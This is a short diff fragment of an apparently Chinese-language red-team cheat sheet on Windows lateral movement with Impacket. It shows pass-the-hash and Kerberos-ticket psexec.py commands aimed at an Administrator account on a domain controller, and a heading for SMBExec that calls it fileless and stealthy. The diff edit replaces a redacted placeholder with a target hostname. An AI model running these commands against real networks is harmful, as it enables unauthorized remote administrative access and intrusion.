@@ -68,7 +68,7 @@ psexec.py -hashes :aabbcc112233 Administrator@192.168.1.100
 
 # Kerberos
 export KRB5CCNAME=/tmp/Administrator.ccache
-psexec.py -k -no-pass CORP.LOCAL/<EMAIL-REDACTED>
+psexec.py -k -no-pass CORP.LOCAL/Administrator@DC01.corp.local
 ```
 
 ### 2.2 SMBExec（无文件落地，较隐蔽）
